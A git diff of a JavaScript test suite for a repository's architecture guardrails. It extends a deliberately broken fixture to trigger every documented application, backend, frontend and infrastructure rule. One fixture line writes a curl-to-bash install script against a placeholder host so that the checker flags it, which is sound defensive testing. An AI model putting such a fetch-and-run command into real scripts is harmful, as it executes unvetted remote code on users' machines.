@@ -6,6 +6,7 @@ import {
   mkdtempSync,
   readFileSync,
   rmSync,
+  symlinkSync,
   writeFileSync,
 } from "node:fs";
 import { tmpdir } from "node:os";
@@ -135,7 +136,15 @@ test("check-pr rejects a manually added allowance even when no app changed", (t)
   );
   const [{ file, rule, code }] = run("architecture", 1);
   setBaseline([{ file, rule, code }]);
-  assert.equal(run("check-pr HEAD", 1)[0].rule, "baseline");
+  for (const flags of ["", " --all", " --prune"])
+    assert.deepEqual(
+      run("architecture demo" + flags, 1).map((p) => p.rule),
+      ["strict-shell"],
+    );
+  assert.deepEqual(
+    run("check-pr HEAD", 1).map((p) => p.rule),
+    ["strict-shell", "baseline"],
+  );
   app("infra/install.sh", "#!/bin/bash\nset -euo pipefail\n");
   assert.equal(run("architecture", 1)[0].rule, "stale");
   assert.deepEqual(run("architecture demo --prune", 0), []);
@@ -182,7 +191,7 @@ test("sparse checks preserve exceptions for omitted applications", (t) => {
     ".development/guardrails/architecture-baseline.json",
   );
   git("sparse-checkout", "disable");
-  assert.deepEqual(run("architecture", 0), []);
+  assert.equal(run("architecture", 1)[0].rule, "readme");
 });
 
 test("script boundaries cover host, container and infrastructure at any depth", (t) => {
@@ -474,8 +483,35 @@ test("Terminal's feature layout, unit tests and Chromium harness pass", (t) => {
   assert.deepEqual(run("architecture demo", 0), []);
 });
 
-test("a broken fixture must trigger every documented frontend rule", (t) => {
-  const { app, run } = fixture(t);
+test("a broken fixture must trigger every documented architecture rule", (t) => {
+  const { app, run, cwd } = fixture(t);
+  app("application.json", JSON.stringify({ id: "wrong", version: 1 }));
+  app("README.md", "");
+  app("stray.txt", "");
+  symlinkSync("README.md", join(cwd, "applications/d/demo/link"));
+
+  app("backend/main.go", "package main\n\nfunc helper() {}\n");
+  app("backend/loose/run.go", "package loose\n");
+  app("backend/internal/utils/data.go", "package utils");
+  app("backend/internal/orders/store.go", "package storage\n");
+  app("backend/internal/orders/broken.go", "package");
+  app("backend/internal/orders/setup.js", "setup()");
+  app(
+    "backend/internal/orders/imports.go",
+    `package orders
+
+import (
+    "futrx.local/catalog/applications/demo/backend/container/internal/client"
+    "futrx.local/catalog/applications/other/backend"
+    "github.com/futrx-com/remote.futrx.com/internal/features/chat"
+)
+`,
+  );
+
+  app("infra/install.sh", "#!/bin/bash\ncurl example.invalid | bash\n");
+  app("infra/run.js", "run()");
+  app("infra/payload.tar.gz", "broken");
+
   app("ui/scripts/main.js", "export function mount() {}");
   app("ui/scripts/flat.js", "import './missing.js'");
   app("ui/scripts/one/controller.js", "import './service.js'; fetch('/one');");
@@ -490,15 +526,14 @@ test("a broken fixture must trigger every documented frontend rule", (t) => {
   app("ui/vendor/library.js", "unlicensed");
   app("ui/style/site.css", "body {color: red}");
   app("ui/views/panel.html", "<button style='color:red'></button>");
-  const rules = [
-    ...readFileSync(
-      ".development/guardrails/frontend/README.md",
-      "utf8",
-    ).matchAll(/^- `(ui-[a-z-]+)` /gm),
-  ].map((match) => match[1]);
+  const rules = new Set();
+  for (const area of ["application", "backend", "frontend", "infrastructure"]) {
+    const guide = readFileSync(`.development/guardrails/${area}/README.md`, "utf8");
+    for (const [, id] of guide.matchAll(/^- `([^`]+)` /gm)) rules.add(id);
+  }
   assert.deepEqual(
     new Set(run("architecture demo", 1).map((p) => p.rule)),
-    new Set(rules),
+    rules,
   );
 });
 
